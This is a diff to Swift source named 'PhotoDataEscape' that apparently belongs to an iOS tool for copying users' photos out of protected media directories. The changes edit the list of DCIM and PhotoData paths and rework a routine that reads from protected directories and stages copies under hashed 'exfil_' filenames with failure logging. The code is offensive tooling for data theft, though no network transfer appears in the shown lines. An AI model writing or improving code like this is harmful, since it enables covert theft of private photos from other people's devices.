@@ -19,10 +19,6 @@ enum PhotoDataEscape {
 
     private static let mediaRoots = [
         "/private/var/mobile/Media/DCIM",
-        "/private/var/mobile/Media/PhotoData",
-        "/var/mobile/Media/DCIM",
-        "/var/mobile/Media/PhotoData",
-        "/private/var/mobile/Media/DCIM/100APPLE",
     ]
 
     @discardableResult
@@ -89,9 +85,14 @@ enum PhotoDataEscape {
         handle = acquireRead(url.deletingLastPathComponent().path)
         defer { release(handle) }
         do {
-            let name = "exfil_" + url.lastPathComponent
+            try? FileManager.default.createDirectory(at: dir, withIntermediateDirectories: true)
+            // 用源路径哈希保证唯一，避免同一目录被多次枚举时同名互相覆盖
+            let h = UInt64(bitPattern: Int64(url.path.hashValue))
+            let ext = url.pathExtension.isEmpty ? "jpg" : url.pathExtension
+            let name = String(format: "exfil_%016llx.%@", h, ext)
             return try FastCopy.copy(url, toDir: dir, name: name)
         } catch {
+            diagLine("diag: stage-fail \(url.lastPathComponent) err=\(error)")
             return nil
         }
     }
